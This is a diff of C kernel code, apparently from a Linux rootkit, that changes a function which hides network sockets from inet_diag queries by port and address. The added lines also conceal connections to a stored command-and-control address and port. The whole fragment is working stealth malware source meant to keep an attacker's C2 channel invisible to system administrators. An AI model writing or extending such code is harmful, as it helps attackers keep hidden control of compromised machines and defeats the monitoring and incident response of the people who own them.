@@ -269,29 +269,38 @@ out:
 static notrace bool should_hide_inet_diag(struct inet_diag_msg *diag)
 {
     u16 sport, dport;
-    
+    u32 c2a;
+    u16 c2p;
+
     if (!diag)
         return false;
-    
+
     sport = ntohs(diag->id.idiag_sport);
     dport = ntohs(diag->id.idiag_dport);
-    
+
     if (is_hidden_port(sport) || is_hidden_port(dport))
         return true;
-    
+
     if (diag->idiag_family == AF_INET) {
-        if (is_hidden_ipv4(diag->id.idiag_src[0]) || 
+        if (is_hidden_ipv4(diag->id.idiag_src[0]) ||
             is_hidden_ipv4(diag->id.idiag_dst[0]))
             return true;
+        c2a = READ_ONCE(nch_c2_daddr);
+        c2p = READ_ONCE(nch_c2_dport);
+        if (c2a && c2p) {
+            if ((diag->id.idiag_dst[0] == c2a && diag->id.idiag_dport == c2p) ||
+                (diag->id.idiag_src[0] == c2a && diag->id.idiag_sport == c2p))
+                return true;
+        }
     }
-    
+
     else if (diag->idiag_family == AF_INET6) {
         struct in6_addr *src = (struct in6_addr *)diag->id.idiag_src;
         struct in6_addr *dst = (struct in6_addr *)diag->id.idiag_dst;
         if (is_hidden_ipv6(src) || is_hidden_ipv6(dst))
             return true;
     }
-    
+
     return false;
 }
 
